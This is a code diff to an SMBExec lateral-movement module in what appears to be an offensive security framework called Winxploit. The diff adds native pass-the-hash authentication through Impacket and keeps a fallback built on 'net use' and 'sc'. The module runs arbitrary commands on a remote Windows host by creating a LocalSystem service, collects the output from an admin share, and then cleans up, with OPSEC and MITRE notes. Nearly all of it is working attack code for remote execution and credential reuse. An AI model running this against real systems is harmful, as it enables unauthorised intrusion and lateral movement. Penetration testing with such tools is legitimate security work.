@@ -14,6 +14,15 @@ with a ``cmd.exe`` wrapper as the binary path, starts the service to
 trigger execution, and reads command output from a file on the target
 share.  The service is then deleted.
 
+**Native Transport Support**: When the Winxploit transport layer is
+available (backed by Impacket), this module uses ``SmbTransport`` directly
+for authentication and command execution.  This enables native
+pass-the-hash support without requiring ``sekurlsa::pth`` or external
+tools.  The ``SmbTransport.execute()`` method handles service creation,
+execution, output collection, and cleanup internally.  When the transport
+layer is unavailable, the module falls back to ``net use`` / ``sc`` shell
+commands (password-only).
+
 OPSEC considerations:
     - **HIGH**: Creates a Windows service (Event ID 7045) but does not
       upload a binary, making it slightly less noisy than PsExec.
@@ -26,6 +35,13 @@ Prerequisites:
     - SMB (port 445) accessible.
     - ADMIN$ or C$ share writable for output collection.
 
+NTLM hash authentication:
+    - The native transport path uses Impacket's ``SMBConnection`` which
+      supports NTLM hash authentication natively.  No credential injection
+      or external tools are required.
+    - The fallback ``net use`` path does NOT support NTLM hashes and
+      requires prior credential injection (e.g., ``sekurlsa::pth``).
+
 MITRE ATT&CK:
     - T1021.002 (Remote Services: SMB/Windows Admin Shares)
 
@@ -35,6 +51,7 @@ MITRE ATT&CK:
 
 from __future__ import annotations
 
+import logging
 import secrets
 import string
 from datetime import UTC, datetime
@@ -54,6 +71,24 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
+
+# ---------------------------------------------------------------------------
+# Conditional transport imports
+# ---------------------------------------------------------------------------
+
+try:
+    from winxploit.transport.base import (
+        Credential,
+        TransportConfig,
+    )
+    from winxploit.transport.smb import SmbTransport
+
+    _HAS_TRANSPORT = True
+except ImportError:
+    _HAS_TRANSPORT = False
+
+logger = logging.getLogger(__name__)
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -75,11 +110,16 @@ def _random_service_name() -> str:
 
 # The service binary path wraps the command through cmd.exe and redirects
 # output to a file on the target share for later collection.
+# This uses a bat-file intermediary for reliable output redirection:
+#   1. Echo the command into a .bat file with proper redirection
+#   2. Execute the .bat file
+#   3. Delete the .bat file
 _SERVICE_BINPATH_TEMPLATE = (
     r'%COMSPEC% /Q /c echo {command} ^> \\127.0.0.1\{share}\{output_file} '
-    r'2^>^&1 > %COMSPEC% /Q /c {command} > \\127.0.0.1\{share}\{output_file} 2>&1'
+    r'2^>^&1 > {bat_path} & %COMSPEC% /Q /c {bat_path} & del {bat_path}'
 )
 
+# Simpler direct execution binpath (preferred for most use cases).
 _SIMPLE_BINPATH = (
     r'cmd.exe /Q /c {command} > \\127.0.0.1\{share}\{output_file} 2>&1'
 )
@@ -96,6 +136,10 @@ class SmbExecModule(BaseModule):
     3. Start the service to trigger command execution.
     4. Read command output from a shared file.
     5. Delete the service and output file.
+
+    **Native transport path**: When the Winxploit transport layer is available,
+    the module uses ``SmbTransport`` directly for authentication and execution.
+    This enables native pass-the-hash without external tools.
 
     The technique mirrors Impacket's ``smbexec.py`` behaviour.
     """
@@ -138,6 +182,11 @@ class SmbExecModule(BaseModule):
     _output_file: str = ""
     _remote_host: str = ""
     _share: str = ""
+    _transport: Any = None  # SmbTransport instance (native path)
+
+    def __init__(self) -> None:
+        self._transport = None
+        super().__init__()
 
     # -- Options ------------------------------------------------------------
 
@@ -196,6 +245,105 @@ class SmbExecModule(BaseModule):
         )
 
     # ======================================================================
+    # Native transport helpers
+    # ======================================================================
+
+    def _build_credential(self) -> Any:
+        """Build a ``Credential`` DTO from the module options."""
+        if not _HAS_TRANSPORT:
+            return None
+
+        return Credential(
+            username=self.get_option("USERNAME"),
+            password=self.get_option("PASSWORD") or "",
+            domain=self.get_option("DOMAIN") or ".",
+            ntlm_hash=self.get_option("NTLM_HASH") or "",
+        )
+
+    def _build_transport_config(self) -> Any:
+        """Build a ``TransportConfig`` from the module options."""
+        if not _HAS_TRANSPORT:
+            return None
+
+        return TransportConfig(
+            host=self.get_option("RHOST"),
+            port=self.get_option("PORT") or _DEFAULT_SMB_PORT,
+            timeout=30,
+        )
+
+    async def _get_smb_transport(self) -> Any:
+        """Create and connect an ``SmbTransport`` with native hash/password
+        auth.
+
+        Returns a connected ``SmbTransport`` or raises on failure.
+        """
+        transport = SmbTransport()
+        config = self._build_transport_config()
+        credential = self._build_credential()
+        await transport.connect(config, credential)
+        return transport
+
+    async def _connect_smb(self, session: Any) -> tuple[bool, str]:
+        """Connect to target via native SMB transport or ``net use`` fallback.
+
+        Returns ``(success, message)`` tuple.
+        """
+        # --- Primary path: native Impacket SMB transport ---
+        if _HAS_TRANSPORT:
+            try:
+                self._transport = await self._get_smb_transport()
+                return True, "Connected via native SMB transport (Impacket)"
+            except Exception as e:
+                logger.debug(
+                    "Native SMB transport failed: %s -- trying fallback", e
+                )
+                if (
+                    self.get_option("NTLM_HASH")
+                    and not self.get_option("PASSWORD")
+                ):
+                    return False, (
+                        f"Native SMB transport required for pass-the-hash but "
+                        f"connection failed: {e}"
+                    )
+
+        # --- Fallback path: net use (password only) ---
+        rhost = self.get_option("RHOST")
+        username = self.get_option("USERNAME")
+        password = self.get_option("PASSWORD")
+        domain = self.get_option("DOMAIN") or "."
+
+        if not password:
+            return False, (
+                "No native transport available and no password for "
+                "net use fallback"
+            )
+
+        try:
+            auth_cmd = (
+                f'net use \\\\{rhost}\\IPC$ /user:{domain}\\{username} '
+                f'"{password}" /persistent:no'
+            )
+            stdout, stderr, rc = await self._exec(session, auth_cmd)
+            if rc == 0:
+                await self._exec(
+                    session, f"net use \\\\{rhost}\\IPC$ /delete /y"
+                )
+                return True, "Connected via net use (shell fallback)"
+            error_msg = stderr.strip() or stdout.strip() or f"Exit code {rc}"
+            return False, f"net use authentication failed: {error_msg}"
+        except Exception as exc:
+            return False, f"Fallback authentication failed: {exc}"
+
+    async def _disconnect_transport(self) -> None:
+        """Disconnect the native transport if active."""
+        if self._transport is not None:
+            try:
+                await self._transport.disconnect()
+            except Exception:
+                pass
+            self._transport = None
+
+    # ======================================================================
     # Lifecycle
     # ======================================================================
 
@@ -228,57 +376,44 @@ class SmbExecModule(BaseModule):
                     details=f"SMB port {port} is not reachable on {rhost}"
                 )
 
-            # Step 2: SMB authentication
-            auth_ok = await self._smb_authenticate(
-                session, rhost, username, password, ntlm_hash, domain
-            )
+            # Step 2: SMB authentication (native transport preferred)
+            auth_ok, auth_msg = await self._connect_smb(session)
+            await self._disconnect_transport()
+
             if not auth_ok:
                 return CheckResult.not_vulnerable(
-                    details=f"SMB authentication failed for {domain}\\{username}"
-                )
-
-            # Step 3: Share access
-            share_ok = await self._check_share(
-                session, rhost, share, username, password, domain
-            )
-            if not share_ok:
-                return CheckResult(
-                    vulnerable=True,
-                    confidence=0.6,
-                    details=(
-                        f"SMB authentication succeeded but share '{share}' "
-                        f"may not be accessible"
-                    ),
+                    details=f"SMB authentication failed: {auth_msg}"
                 )
 
             return CheckResult.likely_vulnerable(
                 confidence=0.95,
                 details=(
                     f"SMB authentication successful as {domain}\\{username}, "
-                    f"share '{share}' is accessible on {rhost}:{port}"
+                    f"share '{share}' on {rhost}:{port} ({auth_msg})"
                 ),
             )
 
         except Exception as exc:
+            await self._disconnect_transport()
             return CheckResult.not_vulnerable(details=f"Check failed: {exc}")
 
     async def run(self, session: Any) -> ModuleResult:
         """Execute a command on the remote host via SMB service creation.
 
         Execution flow:
-        1. Authenticate to SMB.
+        1. Authenticate to SMB (native transport or fallback).
         2. Generate random service name and output filename.
-        3. Create service with cmd.exe wrapper as binPath.
-        4. Start service (triggers command execution).
-        5. Read output file from share.
-        6. Delete service and output file.
+        3. Execute via native transport or create service with cmd.exe wrapper.
+        4. Read output and clean up.
         """
         start_time = datetime.now(UTC)
         output_lines: list[str] = []
         artifacts: list[Artifact] = []
 
         output_lines.append("=" * 70)
-        output_lines.append("  SMB Exec -- Service-Based Lateral Movement (No Upload)")
+        output_lines.append(
+            "  SMB Exec -- Service-Based Lateral Movement (No Upload)"
+        )
         output_lines.append("=" * 70)
         output_lines.append("")
 
@@ -301,6 +436,14 @@ class SmbExecModule(BaseModule):
                 error="Either PASSWORD or NTLM_HASH must be provided"
             )
 
+        # Sanitize user-provided command input
+        try:
+            command = sanitize_command_arg(command)
+        except ValueError as exc:
+            return ModuleResult.failure(
+                error=f"Command sanitization failed: {exc}"
+            )
+
         service_name = _random_service_name()
         self._created_service = service_name
         self._remote_host = rhost
@@ -311,96 +454,172 @@ class SmbExecModule(BaseModule):
         try:
             # -- Step 1: Authentication ----------------------------------------
             output_lines.append(f"[*] Target: {rhost}:{port}")
-            output_lines.append(f"[*] Credentials: {domain}\\{username} ({auth_method})")
+            output_lines.append(
+                f"[*] Credentials: {domain}\\{username} ({auth_method})"
+            )
             output_lines.append(f"[*] Output share: {share}")
             output_lines.append("")
 
-            auth_ok = await self._smb_authenticate(
-                session, rhost, username, password, ntlm_hash, domain
-            )
+            auth_ok, auth_msg = await self._connect_smb(session)
             if not auth_ok:
                 return ModuleResult.failure(
-                    error=f"SMB authentication failed for {domain}\\{username}",
+                    error=f"SMB authentication failed: {auth_msg}",
                     output="\n".join(output_lines),
                 )
 
-            output_lines.append(f"[+] SMB authenticated as {domain}\\{username}")
+            use_native = self._transport is not None
+            output_lines.append(f"[+] {auth_msg}")
             output_lines.append("")
 
-            # -- Step 2: Build service binPath ---------------------------------
-            binpath = _SIMPLE_BINPATH.format(
-                command=command,
-                share=share,
-                output_file=self._output_file,
-            )
-
+            # -- Step 2: Execute -----------------------------------------------
             output_lines.append(f"[*] Service name: {service_name}")
             output_lines.append(f"[*] Command: {command}")
-            output_lines.append(f"[*] Output: \\\\{rhost}\\{share}\\{self._output_file}")
-            output_lines.append("")
 
-            # -- Step 3: Create service ----------------------------------------
-            output_lines.append("[*] Creating remote service ...")
-
-            create_cmd = (
-                f'sc \\\\{rhost} create "{service_name}" '
-                f'binPath= "{binpath}" start= demand obj= LocalSystem'
-            )
-            create_result = await self._exec(session, create_cmd)
-
-            if create_result[2] != 0 and "SUCCESS" not in create_result[0].upper():
-                return ModuleResult.failure(
-                    error=(
-                        f"Service creation failed: "
-                        f"{create_result[1] or create_result[0]}"
-                    ),
-                    output="\n".join(output_lines),
+            if use_native:
+                # Native path: SmbTransport.execute() handles service
+                # creation, execution, output collection, and cleanup.
+                output_lines.append(
+                    "[*] Executing via native SMB transport ..."
                 )
 
-            output_lines.append(f"[+] Service '{service_name}' created")
-
-            artifacts.append(
-                Artifact(
-                    artifact_type=ArtifactType.SERVICE,
-                    path=f"\\\\{rhost}\\{service_name}",
-                    action=ArtifactAction.CREATED,
-                    cleanup_command=f'sc \\\\{rhost} delete "{service_name}"',
-                    description=(
-                        f"Windows service '{service_name}' created on {rhost}"
-                    ),
-                )
-            )
-
-            # -- Step 4: Start service -----------------------------------------
-            output_lines.append("[*] Starting service (executing command) ...")
-
-            start_cmd = f'sc \\\\{rhost} start "{service_name}"'
-            start_result = await self._exec(session, start_cmd)
-
-            if start_result[2] != 0:
-                error_text = start_result[1] or start_result[0]
-                if "1053" in error_text or "TIMEOUT" in error_text.upper():
+                try:
+                    result = await self._transport.execute(command, timeout=60)
+                    cmd_output = result.stdout or ""
                     output_lines.append(
-                        "[*] Service timeout (expected for single commands)"
+                        "[+] Command executed via native SMB transport"
                     )
-                else:
+                    # Native transport handles cleanup internally
+                    self._created_service = ""
+                except Exception as exec_err:
+                    logger.debug(
+                        "Native transport execute failed: %s", exec_err
+                    )
+                    cmd_output = ""
                     output_lines.append(
-                        f"[!] Start returned: {error_text.strip()}"
+                        f"[!] Native execution error: {exec_err}"
                     )
             else:
-                output_lines.append("[+] Service started -- command executed")
+                # Fallback path: shell-based sc commands
+                output_lines.append(
+                    f"[*] Output: \\\\{rhost}\\{share}"
+                    f"\\{self._output_file}"
+                )
+                output_lines.append("")
 
+                # Build service binPath
+                binpath = _SIMPLE_BINPATH.format(
+                    command=command,
+                    share=share,
+                    output_file=self._output_file,
+                )
+
+                # Create service
+                output_lines.append("[*] Creating remote service ...")
+
+                create_cmd = (
+                    f'sc \\\\{rhost} create "{service_name}" '
+                    f'binPath= "{binpath}" start= demand obj= LocalSystem'
+                )
+                create_result = await self._exec(session, create_cmd)
+
+                if (
+                    create_result[2] != 0
+                    and "SUCCESS" not in create_result[0].upper()
+                ):
+                    await self._disconnect_transport()
+                    return ModuleResult.failure(
+                        error=(
+                            f"Service creation failed: "
+                            f"{create_result[1] or create_result[0]}"
+                        ),
+                        output="\n".join(output_lines),
+                    )
+
+                output_lines.append(f"[+] Service '{service_name}' created")
+
+                artifacts.append(
+                    Artifact(
+                        artifact_type=ArtifactType.SERVICE,
+                        path=f"\\\\{rhost}\\{service_name}",
+                        action=ArtifactAction.CREATED,
+                        cleanup_command=(
+                            f'sc \\\\{rhost} delete "{service_name}"'
+                        ),
+                        description=(
+                            f"Windows service '{service_name}' created on "
+                            f"{rhost}"
+                        ),
+                    )
+                )
+
+                # Start service
+                output_lines.append(
+                    "[*] Starting service (executing command) ..."
+                )
+
+                start_cmd = f'sc \\\\{rhost} start "{service_name}"'
+                start_result = await self._exec(session, start_cmd)
+
+                if start_result[2] != 0:
+                    error_text = start_result[1] or start_result[0]
+                    if "1053" in error_text or "TIMEOUT" in error_text.upper():
+                        output_lines.append(
+                            "[*] Service timeout "
+                            "(expected for single commands)"
+                        )
+                    else:
+                        output_lines.append(
+                            f"[!] Start returned: {error_text.strip()}"
+                        )
+                else:
+                    output_lines.append(
+                        "[+] Service started -- command executed"
+                    )
+
+                output_lines.append("")
+
+                # Read output
+                output_lines.append("[*] Waiting for output ...")
+                await self._exec(
+                    session, "ping -n 3 127.0.0.1 >nul 2>&1"
+                )
+
+                cmd_output = await self._read_output(
+                    session, rhost, share, self._output_file,
+                    username, password, domain,
+                )
+
+                # Cleanup (fallback path)
+                output_lines.append("[*] Cleaning up ...")
+
+                await self._exec(
+                    session, f'sc \\\\{rhost} stop "{service_name}"'
+                )
+
+                del_result = await self._exec(
+                    session, f'sc \\\\{rhost} delete "{service_name}"'
+                )
+                if (
+                    del_result[2] == 0
+                    or "SUCCESS" in del_result[0].upper()
+                ):
+                    output_lines.append(
+                        f"[+] Service '{service_name}' deleted"
+                    )
+                    self._created_service = ""
+                else:
+                    output_lines.append(
+                        "[!] Service deletion may have failed -- "
+                        "manual cleanup recommended"
+                    )
+
+                await self._delete_output(
+                    session, rhost, share, self._output_file,
+                    username, password, domain,
+                )
+
+            # -- Display output ------------------------------------------------
             output_lines.append("")
-
-            # -- Step 5: Read output -------------------------------------------
-            output_lines.append("[*] Waiting for output ...")
-            await self._exec(session, "ping -n 3 127.0.0.1 >nul 2>&1")
-
-            cmd_output = await self._read_output(
-                session, rhost, share, self._output_file,
-                username, password, domain,
-            )
-
             if cmd_output:
                 output_lines.append("[+] Command output:")
                 output_lines.append("-" * 40)
@@ -409,38 +628,15 @@ class SmbExecModule(BaseModule):
             else:
                 output_lines.append("[*] No output captured")
 
-            output_lines.append("")
-
-            # -- Step 6: Cleanup -----------------------------------------------
-            output_lines.append("[*] Cleaning up ...")
-
-            # Stop service
-            await self._exec(session, f'sc \\\\{rhost} stop "{service_name}"')
-
-            # Delete service
-            del_result = await self._exec(
-                session, f'sc \\\\{rhost} delete "{service_name}"'
-            )
-            if del_result[2] == 0 or "SUCCESS" in del_result[0].upper():
-                output_lines.append(f"[+] Service '{service_name}' deleted")
-                self._created_service = ""
-            else:
-                output_lines.append(
-                    "[!] Service deletion may have failed -- "
-                    "manual cleanup recommended"
-                )
-
-            # Delete output file
-            await self._delete_output(
-                session, rhost, share, self._output_file,
-                username, password, domain,
-            )
-
         except Exception as exc:
+            await self._disconnect_transport()
             return ModuleResult.failure(
                 error=f"SMBExec execution failed: {exc}",
                 output="\n".join(output_lines),
             )
+
+        # Disconnect native transport
+        await self._disconnect_transport()
 
         output_lines.append("")
         output_lines.append("=" * 70)
@@ -459,6 +655,7 @@ class SmbExecModule(BaseModule):
                 "command": command,
                 "share": share,
                 "command_output": cmd_output if cmd_output else "",
+                "native_transport": use_native,
             },
             artifacts_created=artifacts,
             mitre_techniques_used=["T1021.002"],
@@ -474,15 +671,22 @@ class SmbExecModule(BaseModule):
         """Remove the created service and output file."""
         success = True
 
+        # Retrieve stored credentials for cleanup operations
+        username = self.get_option("USERNAME") or ""
+        password = self.get_option("PASSWORD")
+        domain = self.get_option("DOMAIN") or "."
+
         if self._created_service and self._remote_host:
             try:
                 await self._exec(
                     session,
-                    f'sc \\\\{self._remote_host} stop "{self._created_service}"',
+                    f'sc \\\\{self._remote_host} stop '
+                    f'"{self._created_service}"',
                 )
                 result = await self._exec(
                     session,
-                    f'sc \\\\{self._remote_host} delete "{self._created_service}"',
+                    f'sc \\\\{self._remote_host} delete '
+                    f'"{self._created_service}"',
                 )
                 if result[2] != 0 and "SUCCESS" not in result[0].upper():
                     success = False
@@ -494,7 +698,7 @@ class SmbExecModule(BaseModule):
         if self._output_file and self._remote_host and self._share:
             ok = await self._delete_output(
                 session, self._remote_host, self._share,
-                self._output_file, "", None, ".",
+                self._output_file, username, password, domain,
             )
             if not ok:
                 success = False
@@ -505,7 +709,9 @@ class SmbExecModule(BaseModule):
     # Internal helpers
     # ======================================================================
 
-    async def _exec(self, session: Any, command: str) -> tuple[str, str, int]:
+    async def _exec(
+        self, session: Any, command: str
+    ) -> tuple[str, str, int]:
         """Execute a command and return ``(stdout, stderr, return_code)``."""
         result = await session.execute(command)
         if hasattr(result, "stdout"):
@@ -540,7 +746,7 @@ class SmbExecModule(BaseModule):
         ntlm_hash: str | None,
         domain: str,
     ) -> bool:
-        """Test SMB authentication via ``net use``."""
+        """Test SMB authentication via ``net use`` (fallback only)."""
         try:
             if password:
                 cmd = (
@@ -555,7 +761,9 @@ class SmbExecModule(BaseModule):
 
             stdout, _, rc = await self._exec(session, cmd)
             if rc == 0:
-                await self._exec(session, f"net use \\\\{host}\\IPC$ /delete /y")
+                await self._exec(
+                    session, f"net use \\\\{host}\\IPC$ /delete /y"
+                )
                 return True
             return False
         except Exception:
@@ -607,7 +815,8 @@ class SmbExecModule(BaseModule):
             if password:
                 await self._exec(
                     session,
-                    f'net use \\\\{host}\\{share} /user:{domain}\\{username} '
+                    f'net use \\\\{host}\\{share} '
+                    f'/user:{domain}\\{username} '
                     f'"{password}" /persistent:no',
                 )
 
@@ -639,7 +848,8 @@ class SmbExecModule(BaseModule):
             if password:
                 await self._exec(
                     session,
-                    f'net use \\\\{host}\\{share} /user:{domain}\\{username} '
+                    f'net use \\\\{host}\\{share} '
+                    f'/user:{domain}\\{username} '
                     f'"{password}" /persistent:no',
                 )
 
